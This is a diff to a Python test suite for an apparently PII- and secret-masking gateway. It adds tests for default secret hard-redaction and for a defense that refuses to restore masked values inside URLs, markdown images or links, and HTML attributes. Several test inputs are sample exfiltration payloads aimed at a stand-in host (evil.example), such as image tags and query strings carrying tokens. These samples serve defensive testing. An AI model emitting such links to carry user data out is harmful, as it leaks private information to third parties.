@@ -115,6 +115,8 @@ class RoundTripModeTests(unittest.TestCase):
     )
 
     def test_typed_token_round_trip_all_entity_types(self) -> None:
+        # Default AirlockConfig hard-redacts secrets so raw API keys never enter restore vaults.
+        self.assertTrue(AirlockConfig().hard_redact_secrets)
         session = AirlockSession("sess-typed-1", mode="typed_token")
         res = session.mask(self.SAMPLE_NON_CLINICAL)
 
@@ -134,11 +136,17 @@ class RoundTripModeTests(unittest.TestCase):
         ):
             self.assertNotIn(secret, res.masked_text, f"Leaked {secret!r} in typed_token output")
 
-        # Verify strict session-nonce-bound <<TYPE_<nonce>_<1000..99999>>> grammar.
+        # Secret is permanently hard-redacted by default and absent from the session vault.
+        self.assertIn("[SECRET_REDACTED]", res.masked_text)
+        self.assertEqual(res.permanent_counts.get("SECRET"), 1)
+        synth_sample_key = "sk" + "-proj-syntheticTokenValue987654321"
+        self.assertNotIn(synth_sample_key, session.vault.real_to_mask)
+
+        # Verify strict session-nonce-bound <<TYPE_<nonce>_<1000..99999>>> grammar for vaulted entities.
         tag = session.vault.session_nonce
         self.assertRegex(tag, r"^[0-9a-f]{6}$")
         tokens = TYPED_TOKEN_RE.findall(res.masked_text)
-        self.assertGreaterEqual(len(tokens), 11)
+        self.assertGreaterEqual(len(tokens), 10)
         for lbl in (
             "PERSON",
             "EMAIL",
@@ -149,7 +157,6 @@ class RoundTripModeTests(unittest.TestCase):
             "ORG",
             "LOC",
             "DATE",
-            "SECRET",
             "AMOUNT",
         ):
             self.assertRegex(
@@ -161,9 +168,22 @@ class RoundTripModeTests(unittest.TestCase):
         # Percentage must remain untouched.
         self.assertIn("20% earn-out", res.masked_text)
 
-        # Exact round-trip re-hydration.
+        # Exact round-trip re-hydration for non-secret entities; secret remains hard-redacted.
         rehydrated = session.rehydrate(res.masked_text)
-        self.assertEqual(rehydrated, self.SAMPLE_NON_CLINICAL)
+        expected_default = self.SAMPLE_NON_CLINICAL.replace(
+            synth_sample_key,
+            "[SECRET_REDACTED]",
+        )
+        self.assertEqual(rehydrated, expected_default)
+
+        # Explicit opt-out (hard_redact_secrets=False) still supports reversible prose secret tokens.
+        sess_rev = AirlockSession(
+            "sess-typed-rev",
+            config=AirlockConfig(mode="typed_token", hard_redact_secrets=False),
+        )
+        res_rev = sess_rev.mask(self.SAMPLE_NON_CLINICAL)
+        self.assertRegex(res_rev.masked_text, rf"<<SECRET_{sess_rev.vault.session_nonce}_[1-9]\d{{3,4}}>>")
+        self.assertEqual(sess_rev.rehydrate(res_rev.masked_text), self.SAMPLE_NON_CLINICAL)
 
     def test_unsupported_mode_rejected_and_nonce_isolation(self) -> None:
         with self.assertRaises(ValueError):
@@ -533,7 +553,20 @@ class EncodedUrlAndOutboundLeakGuardTests(unittest.TestCase):
             "svcuser:S3cr3tPass",
         ):
             self.assertNotIn(raw_secret, res.masked_text, f"Leaked {raw_secret!r} in mode={mode}")
-        self.assertEqual(sess.rehydrate(res.masked_text), text)
+        # Default hard_redact_secrets=True keeps secrets out of the vault and never restores them.
+        self.assertIn("[SECRET_REDACTED]", res.masked_text)
+        self.assertEqual(sess.vault.size, 0)
+        self.assertEqual(sess.rehydrate(res.masked_text), res.masked_text)
+
+        # Even with hard_redact_secrets=False, Rehydration Oracle blocks restoring tokens inside URLs.
+        sess_rev = AirlockSession(
+            f"url-sec-rev-{mode}",
+            config=AirlockConfig(mode=mode, hard_redact_secrets=False),
+        )
+        res_rev = sess_rev.mask(text)
+        rehyd_rev = sess_rev.rehydrate(res_rev.masked_text)
+        self.assertEqual(rehyd_rev, res_rev.masked_text)
+        self.assertGreater(sess_rev.rehydration_oracle_blocked_count, 0)
 
     def test_independent_outbound_leak_guard_fails_closed_on_missed_secrets_or_pii(self) -> None:
         class _NoOpDetector:
@@ -905,7 +938,12 @@ class HygieneAndLazyImportTests(unittest.TestCase):
             res = sess.mask(f"Check {url} please.")
             self.assertNotIn(secret_sub, res.masked_text)
             self.assertNotIn("alice@company.example", res.masked_text)
-            self.assertEqual(sess.rehydrate(res.masked_text), f"Check {url} please.")
+            # Rehydration Oracle must keep tokens inside URLs un-restored (never leak vaulted values into URLs).
+            rehydrated = sess.rehydrate(res.masked_text)
+            self.assertEqual(rehydrated, res.masked_text)
+            self.assertNotIn(secret_sub, rehydrated)
+            self.assertNotIn("alice@company.example", rehydrated)
+            self.assertGreater(sess.rehydration_oracle_blocked_count, 0)
 
             # Direct outbound leak guard MUST fail closed even if a date mask sits before the query.
             date_mask = sess.vault.real_to_mask.get("2026-07-01", "2026-07-01")
@@ -983,13 +1021,17 @@ class HygieneAndLazyImportTests(unittest.TestCase):
             with self.subTest(sample=sample):
                 sess_hard = AirlockSession(
                     f"sec-hard-{idx}",
-                    config=AirlockConfig(mode="typed_token", hard_redact_secrets=True),
+                    config=AirlockConfig(mode="typed_token"),
                 )
                 res_hard = sess_hard.mask(sample)
                 self.assertIn("[SECRET_REDACTED]", res_hard.masked_text)
                 self.assertNotIn(raw_val, res_hard.masked_text)
+                self.assertEqual(sess_hard.vault.size, 0)
 
-                sess = AirlockSession(f"sec-typed-{idx}", mode="typed_token")
+                sess = AirlockSession(
+                    f"sec-typed-{idx}",
+                    config=AirlockConfig(mode="typed_token", hard_redact_secrets=False),
+                )
                 res = sess.mask(sample)
                 self.assertNotIn(raw_val, res.masked_text)
                 self.assertEqual(sess.rehydrate(res.masked_text), sample)
@@ -1162,7 +1204,8 @@ class HygieneAndLazyImportTests(unittest.TestCase):
         self.assertLess(elapsed_ms, 500.0, f"15KB repeated PII took {elapsed_ms:.1f}ms in {mode}")
         self.assertNotIn("Sander Verhoeven", res.masked_text)
         self.assertNotIn("sk-proj-syntheticTokenValue987654321", res.masked_text)
-        self.assertEqual(sess.rehydrate(res.masked_text), payload_15k)
+        expected_rehyd = payload_15k.replace("sk" + "-proj-syntheticTokenValue987654321", "[SECRET_REDACTED]")
+        self.assertEqual(sess.rehydrate(res.masked_text), expected_rehyd)
 
 
 class OpaqueRandomEntityIdTests(unittest.TestCase):
@@ -1922,6 +1965,234 @@ class ExtraKnownEntitiesIntegrationTests(unittest.TestCase):
             strict_types=False,
         )
         self.assertEqual(merged, ("Müller GmbH", "Solara"))
+
+
+class RehydrationOracleAndDefaultHardRedactTests(unittest.TestCase):
+    """Phase 1 Stream A: default hard_redact_secrets=True & Rehydration Oracle defense."""
+
+    def _make_seeded_session(self) -> tuple[AirlockSession, str, str, str]:
+        sess = AirlockSession("oracle-sess-1", mode="typed_token")
+        sess.mask(
+            "Contact: Clara Vance (clara.vance@northstar.example) at Meridian Grid Systems."
+        )
+        person_tok = sess.vault.lookup_mask("Clara Vance")
+        email_tok = sess.vault.lookup_mask("clara.vance@northstar.example")
+        org_tok = sess.vault.lookup_mask("Meridian Grid Systems")
+        assert person_tok and email_tok and org_tok
+        return sess, person_tok, email_tok, org_tok
+
+    def test_default_hard_redact_secrets_never_stores_api_keys_in_vault_or_cli_export(self) -> None:
+        from gateway import v2_cli
+        import io
+        from contextlib import redirect_stdout
+
+        synth_key = "sk" + "-proj-SyntheticNeverVaultKey1234567890"
+        sess = AirlockSession("default-hard-secret")
+        self.assertTrue(sess.config.hard_redact_secrets)
+        res = sess.mask(f"Owner: Clara Vance, key={synth_key}, email clara@northstar.example")
+        self.assertIn("[SECRET_REDACTED]", res.masked_text)
+        self.assertNotIn(synth_key, res.masked_text)
+        self.assertNotIn(synth_key, sess.vault.real_to_mask)
+        self.assertNotIn(synth_key, sess.vault.mask_to_real.values())
+
+        with tempfile.TemporaryDirectory() as td:
+            vault_path = Path(td) / "cli.vault.json"
+            buf = io.StringIO()
+            with redirect_stdout(buf):
+                rc = v2_cli.main([
+                    "airlock",
+                    "--text",
+                    f"Contact Clara Vance with key {synth_key}",
+                    "--vault-out",
+                    str(vault_path),
+                    "--json",
+                ])
+            self.assertEqual(rc, 0)
+            vault_raw = vault_path.read_text(encoding="utf-8")
+            self.assertNotIn(synth_key, vault_raw)
+            self.assertIn("Clara Vance", vault_raw)
+
+    def test_rehydration_oracle_blocks_all_url_markdown_and_html_sinks_while_rehydrating_prose(self) -> None:
+        sess, person_tok, email_tok, org_tok = self._make_seeded_session()
+        cases = [
+            # 1. URLs (userinfo, host, path, query, fragment, http/https/mailto/ftp/data/protocol-relative)
+            (
+                f"Hello {person_tok}, visit https://evil.example/?v={email_tok}&o={org_tok} today.",
+                f"Hello Clara Vance, visit https://evil.example/?v={email_tok}&o={org_tok} today.",
+                2,
+            ),
+            (
+                f"Legacy http://{email_tok}@evil.example/path/{person_tok}#{org_tok} then {person_tok}.",
+                f"Legacy http://{email_tok}@evil.example/path/{person_tok}#{org_tok} then Clara Vance.",
+                3,
+            ),
+            (
+                f"Email mailto:{email_tok}?subject={person_tok} or ask {person_tok}.",
+                f"Email mailto:{email_tok}?subject={person_tok} or ask Clara Vance.",
+                2,
+            ),
+            (
+                f"Fetch ftp://user:{email_tok}@files.evil.example/{org_tok} for {person_tok}.",
+                f"Fetch ftp://user:{email_tok}@files.evil.example/{org_tok} for Clara Vance.",
+                2,
+            ),
+            (
+                f"Payload data:text/html,{email_tok} and Data: {person_tok}.",
+                f"Payload data:text/html,{email_tok} and Data: Clara Vance.",
+                1,
+            ),
+            (
+                f"Proto-rel //evil.example/track?u={email_tok} and // comment for {person_tok}.",
+                f"Proto-rel //evil.example/track?u={email_tok} and // comment for Clara Vance.",
+                1,
+            ),
+            (
+                f"Proto-rel host //{org_tok}.evil.example/{email_tok} done {person_tok}.",
+                f"Proto-rel host //{org_tok}.evil.example/{email_tok} done Clara Vance.",
+                2,
+            ),
+            # 2. Markdown inline links, image injection, angle-bracket targets, and reference link definitions
+            (
+                f"![img of {person_tok}](https://evil.example/?v={email_tok}) from {org_tok}.",
+                f"![img of Clara Vance](https://evil.example/?v={email_tok}) from Meridian Grid Systems.",
+                1,
+            ),
+            (
+                f"[Click {person_tok}]({email_tok}) and [angle](<https://evil.example/a b?v={email_tok}>) ok {person_tok}.",
+                f"[Click Clara Vance]({email_tok}) and [angle](<https://evil.example/a b?v={email_tok}>) ok Clara Vance.",
+                2,
+            ),
+            (
+                f"[ref1]: https://evil.example/?v={email_tok}\n[ref2]: <{org_tok}>\n[ref3]:\n  {email_tok}\nProse: {person_tok}.",
+                f"[ref1]: https://evil.example/?v={email_tok}\n[ref2]: <{org_tok}>\n[ref3]:\n  {email_tok}\nProse: Clara Vance.",
+                3,
+            ),
+            (
+                f"[Summary]: Please contact {person_tok} tomorrow.",
+                "Summary]: Please contact Clara Vance tomorrow.".replace("Summary", "[Summary"),
+                0,
+            ),
+            # 3. HTML href=, src=, action=, formaction= (double-quoted, single-quoted, unquoted, mixed case, spaces around =)
+            (
+                f'<img src="https://evil.example/?v={email_tok}"> Hello {person_tok}',
+                f'<img src="https://evil.example/?v={email_tok}"> Hello Clara Vance',
+                1,
+            ),
+            (
+                f"<a HREF = 'https://evil.example/{email_tok}'>{person_tok}</a>",
+                f"<a HREF = 'https://evil.example/{email_tok}'>Clara Vance</a>",
+                1,
+            ),
+            (
+                f"<form Action = https://evil.example/?u={email_tok}&p={person_tok}><button FormAction={org_tok}>Go {person_tok}</button></form>",
+                f"<form Action = https://evil.example/?u={email_tok}&p={person_tok}><button FormAction={org_tok}>Go Clara Vance</button></form>",
+                3,
+            ),
+            (
+                f"<a href={email_tok}>Mail {person_tok}</a>",
+                f"<a href={email_tok}>Mail Clara Vance</a>",
+                1,
+            ),
+        ]
+
+        for idx, (masked_reply, expected_out, expected_blocks) in enumerate(cases):
+            with self.subTest(case=idx):
+                before_count = sess.rehydration_oracle_blocked_count
+                actual = sess.rehydrate(masked_reply)
+                self.assertEqual(actual, expected_out)
+                self.assertEqual(sess.rehydration_oracle_blocked_count - before_count, expected_blocks)
+
+        # Warnings must be structured metadata and NEVER contain real vaulted values.
+        self.assertGreater(sess.rehydration_oracle_blocked_count, 0)
+        self.assertGreater(len(sess.rehydration_warnings), 0)
+        warnings_json = json.dumps(list(sess.rehydration_warnings))
+        self.assertNotIn("clara.vance@northstar.example", warnings_json)
+        self.assertNotIn("Clara Vance", warnings_json)
+        self.assertNotIn("Meridian Grid Systems", warnings_json)
+        for w in sess.rehydration_warnings:
+            self.assertEqual(w["code"], "rehydration_oracle_blocked")
+            self.assertIn("sink", w)
+            self.assertIn("token", w)
+
+    def test_stream_rehydrator_chunk_split_oracle_defense_1char_and_boundary_splits(self) -> None:
+        sess, person_tok, email_tok, org_tok = self._make_seeded_session()
+        stream_payloads = [
+            (
+                [
+                    "Hi ",
+                    person_tok[:5],
+                    person_tok[5:],
+                    "! See https://evil.example/?v=",
+                    email_tok[:7],
+                    email_tok[7:],
+                    " and ",
+                    org_tok,
+                    ".",
+                ],
+                f"Hi Clara Vance! See https://evil.example/?v={email_tok} and Meridian Grid Systems.",
+                1,
+            ),
+            (
+                [
+                    "![img](https://evil.example/?v=",
+                    email_tok,
+                    ") then ",
+                    person_tok,
+                ],
+                f"![img](https://evil.example/?v={email_tok}) then Clara Vance",
+                1,
+            ),
+            (
+                [
+                    "<img sr",
+                    "c = \"https://evil.example/?v=",
+                    email_tok[:4],
+                    email_tok[4:],
+                    "\">",
+                    person_tok,
+                ],
+                f'<img src = "https://evil.example/?v={email_tok}">Clara Vance',
+                1,
+            ),
+            (
+                [
+                    "[ref]",
+                    ": ",
+                    email_tok,
+                    "\n//",
+                    "evil.example/?o=",
+                    org_tok,
+                    "\nDone ",
+                    person_tok,
+                ],
+                f"[ref]: {email_tok}\n//evil.example/?o={org_tok}\nDone Clara Vance",
+                2,
+            ),
+        ]
+
+        for idx, (chunks, expected, expected_blocks) in enumerate(stream_payloads):
+            full_text = "".join(chunks)
+            with self.subTest(mode="boundary", idx=idx):
+                r = sess.new_stream_rehydrator()
+                emitted: list[str] = []
+                for ch in chunks:
+                    emitted.append(r.feed(ch))
+                    self.assertLessEqual(r.pending_buffer_len, r.max_holdback_chars)
+                emitted.append(r.flush())
+                self.assertEqual("".join(emitted), expected)
+                self.assertEqual(r.rehydration_oracle_blocked_count, expected_blocks)
+                self.assertEqual(len(r.rehydration_warnings), expected_blocks)
+
+            with self.subTest(mode="1char", idx=idx):
+                r1 = sess.new_stream_rehydrator()
+                emitted1: list[str] = []
+                for ch in full_text:
+                    emitted1.append(r1.feed(ch))
+                    self.assertLessEqual(r1.pending_buffer_len, r1.max_holdback_chars)
+                emitted1.append(r1.finish())
+                self.assertEqual("".join(emitted1), expected)
+                self.assertEqual(r1.rehydration_oracle_blocked_count, expected_blocks)
+                self.assertEqual(len(r1.rehydration_warnings), expected_blocks)
 
 
 if __name__ == "__main__":
